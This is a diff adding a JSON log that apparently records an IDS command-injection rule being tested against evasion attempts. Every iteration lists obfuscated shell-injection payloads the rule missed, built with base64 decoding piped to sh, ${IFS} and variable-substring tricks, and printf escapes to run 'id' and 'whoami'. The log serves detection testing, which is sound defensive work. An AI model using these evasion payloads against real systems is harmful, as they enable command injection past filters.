@@ -1,0 +1,31 @@
+[
+    {
+        "iteration": 1,
+        "rule": "alert tcp any any -> any any (msg:\"Potential Command Injection Attempt\"; flow:to_server,established; content:\"; id; whoami\"; nocase; sid:1000001; rev:1;)",
+        "missed_count": 2,
+        "missed_payloads": [
+            ";${PATH:0:1}i${PATH:0:1}d;$(printf \"\\x77\\x68\\x6f\\x61\\x6d\\x69\")",
+            ";e''c''ho${IFS}''aWQKd2hvYW1pCg==|base64${IFS}''-d|sh"
+        ],
+        "timestamp": "2026-03-08T02:17:42.416291"
+    },
+    {
+        "iteration": 2,
+        "rule": "alert tcp any any -> any any (msg:\"Potential Command Injection Attempt\"; flow:to_server,established; content:\"; id; whoami\"; nocase; sid:1000001; rev:1;)",
+        "missed_count": 2,
+        "missed_payloads": [
+            "; ${PATH:0:1}${PWD:0:1}${SHLVL:0:1}${#}${0:0:1} ; ${USER:0:1}${HOME:0:1}${0:0:1}${SHELL:0:1}${#}",
+            "; echo aWQ7IHdob2FtaQo= | $(printf '\\142\\141\\163\\145\\066\\064') -d | $(printf '\\142\\141\\163\\150') #"
+        ],
+        "timestamp": "2026-03-08T02:17:58.925877"
+    },
+    {
+        "iteration": 3,
+        "rule": "alert tcp any any -> any any (msg:\"Potential Command Injection Attempt\"; flow:to_server,established; content:\"; id; whoami\"; nocase; sid:1000001; rev:1;)",
+        "missed_count": 1,
+        "missed_payloads": [
+            "; $(echo aWQ= | base64 -d); $(echo d2hvYW1p | base64 -d)"
+        ],
+        "timestamp": "2026-03-08T02:18:07.152426"
+    }
+]
